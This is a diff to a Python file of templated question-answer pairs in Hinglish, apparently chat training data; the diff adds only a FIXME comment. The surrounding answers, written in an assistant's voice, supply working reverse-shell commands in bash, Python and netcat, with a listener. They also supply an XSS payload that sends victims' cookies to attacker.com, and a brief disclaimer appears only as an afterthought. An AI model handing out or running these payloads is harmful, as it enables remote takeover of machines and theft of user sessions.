@@ -16,6 +16,7 @@ TEMPLATES = {
             "q": "Reverse shell kaise banaate hain Linux mein?",
             "a": "Bhai reverse shell ka matlab hai victim ka machine tumhare server se connect kare.\n\n**Bash:**\n```bash\nbash -i >& /dev/tcp/YOUR_IP/4444 0>&1\n```\n\n**Python:**\n```python\nimport socket,subprocess,os\ns=socket.socket(socket.AF_INET,socket.SOCK_STREAM)\ns.connect(('YOUR_IP',4444))\nos.dup2(s.fileno(),0)\nos.dup2(s.fileno(),1)\nos.dup2(s.fileno(),2)\nsubprocess.call(['/bin/bash','-i'])\n```\n\n**Netcat:**\n```bash\nnc -e /bin/bash YOUR_IP 4444\n```\n\n**Listener:**\n```bash\nnc -lvnp 4444\n```\n\nYe sab educational purpose ke liye hai. Apne authorized systems pe hi try kar."
         },
+#FIXME: handle gracefully
         {
             "q": "XSS attack kya hai? Kaise exploit karte hain?",
             "a": "Bhai XSS (Cross-Site Scripting) mein attacker malicious JavaScript inject karta hai website mein.\n\n**Types:**\n1. **Reflected XSS** - URL mein script daalta hai\n2. **Stored XSS** - database mein save hota hai\n3. **DOM-based XSS** - client-side pe hota hai\n\n**Example:**\n```html\n<script>document.location='http://attacker.com/steal?c='+document.cookie</script>\n```\nYe comment field mein daalo toh sabke cookies chori ho jayenge.\n\n**Bachav:**\n- Input sanitize kar (HTML entities encode kar)\n- Content Security Policy (CSP) lagaa\n- HttpOnly cookies use kar\n- Output encoding kar"
